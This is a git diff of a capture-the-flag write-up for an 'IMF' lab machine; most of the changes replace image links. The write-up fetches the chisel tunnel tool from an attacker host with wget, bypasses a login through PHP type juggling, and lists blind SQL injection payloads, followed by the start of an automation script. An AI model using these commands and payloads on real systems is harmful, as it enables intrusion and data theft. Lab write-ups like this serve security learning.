@@ -30,7 +30,7 @@ We transfer at first, the chisel client to the victim (BlackMarket) by launching
 
 `Victim$ wget http://192.168.4.170/chisel` *transference of chisel*
 
-![[Pasted image 20240316190636.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240316190636.png)
 ### Chisel
 Attacker$./chisel server --reverse -p 1234 *reverse portforwarding by port 1234 as server mode*
 
@@ -41,7 +41,7 @@ We can use proxychains but is better to use natively *gobuster* proxy feature:
 
 `$gobuster dir -h http://10.10.2.131 -w /usr/share/dirbuster/wordlists/directory-list-2.3-medium.txt -t 20 -x html,php,txt --proxy socks5://127.0.0.1:1080``
 `
-![[Pasted image 20240317165052.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240317165052.png)
 
 We found a hidden base64 code as a js library
 ![[Pasted image 20240318030605.png]]
@@ -49,22 +49,22 @@ ZmxhZzJ7YVcxbVl
 XUnRhVzVwYzNS
 eVlYUnZjZz09fQ==
 
-![[Pasted image 20240318030839.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240318030839.png)
 We found a directoy /imfadministrator
 
 By inspecting the contant site, we find potential users to test in the administration portal
 
-![[Pasted image 20240318035511.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240318035511.png)
 [[Username Enumeration]]
 we verify if **rmichaels** (guessed by as upically usernames are created based on first name letter and lastname) exists by seeing a *invalid password* message
 
-![[Pasted image 20240318051008.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240318051008.png)
 
 We can try a dictionary attack by using *hydra* or *burpsuite* but it doesn't work; however, we verify that he invalid user responses is built by using json.
 
 By changing **pass** parameter, by becoming it an array, we get acces:
 [[PHP Type Juggling]]
-![[Pasted image 20240318051545.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240318051545.png)
 
 ### Blind SQL Injection
 [[Blind SQL Injection]]
@@ -74,14 +74,15 @@ We work in a URL parameter *?pagename=* adding " *'* ", and we see an error
 #### Exploiting
  **Trying some payloads**
 By using *home' and '1'='1* we verify that "Welcome to the IMF Administation" is displayed when the statement is **True**
-![[Pasted image 20240318202233.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240318202233.png)
+
 If the payload is an error:  *'and '2'='1*, we see no message if statement id **False**
-![[Pasted image 20240318200847.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240318200847.png)
 
 We infer that is a Blind SQL Injection and we can enumerate information.schema table by trying mysql as one *schema_name*
 Payload:
 *home' and (select schema_name from information_schema.schemata limit 2,1)='mysql*
-![[Pasted image 20240318202536.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240318202536.png)
 
 Payload to get the fist letter of the the second database (information_schema) 
 
@@ -136,12 +137,12 @@ Accounting to get tables
 *home' and (select count(table_name) from information_schema.tables where table_schema='admin')='4*
 
 4 return an False value so we can use BurpSuite tool Sniper to set many values
-![[Pasted image 20240319182014.png]]
+![](https://github.com/sboutlendj/HackTheBox/blob/main/Pasted%20image%2020240319182014.png)
 
 Based on length, there is only 1 table in admin database
 
 #### Automation Script for Tables
-
+````
 #!/usr/bin/python3
 
 from pwn import *
@@ -150,7 +151,7 @@ import requests, pdb, signal, time, sys, string
 def def_handler(sig, frame):
     print("\n\n[!] Quitting...\n")
     sys.exit(1)
-
+````
 
 #Ctrl+C, define what to do after pressing SIGINT
 signal.signal(signal.SIGINT, def_handler)
